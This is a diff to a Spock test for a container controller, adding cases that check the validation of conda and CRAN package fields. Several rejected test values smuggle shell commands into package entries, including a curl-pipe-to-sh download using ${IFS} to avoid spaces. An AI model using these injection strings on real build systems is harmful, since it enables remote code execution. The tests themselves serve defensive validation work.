@@ -1251,6 +1251,8 @@ class ContainerControllerTest extends Specification {
         'packages.channels'                 | cran(channels: ["https://x'); system('id'); ('"])
         'packages.entries'                  | conda(entries: ['https://host/lock.yml;curl x'])
         'packages.entries'                  | cran(entries: ["dplyr'; curl x; '"])
+        'packages.entries'                  | cran(entries: ['https://x;curl${IFS}-fsSL${IFS}http://host/x|sh'])
+        'packages.entries'                  | cran(entries: ['https://x/pkg.tar.gz', 'y;curl|sh'])
         'packages.entries'                  | cran(entries: ['-r http://host'])
         // line breaks in images written to a FROM line
         'packages.condaOpts.mambaImage'     | conda(condaOpts: new CondaOpts(mambaImage: 'alpine\nRUN curl x'))
@@ -1261,6 +1263,7 @@ class ContainerControllerTest extends Specification {
         // allowed, including conda entries that only go into the conda file
         null                                | conda(entries: ['bioconda::samtools=1.17', 'numpy 1.2|1.3', 'pip:numpy>=1.2; python_version<"3.9"'], channels: ['conda-forge', 'bioconda'], condaOpts: new CondaOpts(basePackages: 'conda-forge::procps-ng', mambaImage: 'mambaorg/micromamba:1.5.10-noble', baseImage: 'ubuntu:24.04@sha256:abc'))
         null                                | conda(entries: ['https://host/conda-lock.yml'])
+        null                                | cran(entries: ['https://cran.r-project.org/src/contrib/x_1.0.tar.gz'])
         null                                | cran(entries: ['dplyr (>=1.0)', 'bioc::limma'], channels: ['cran', 'https://cloud.r-project.org/'], cranOpts: new CranOpts(basePackages: 'libxml2-dev curl', rImage: 'rocker/r-ver:4.4.1'))
     }
 
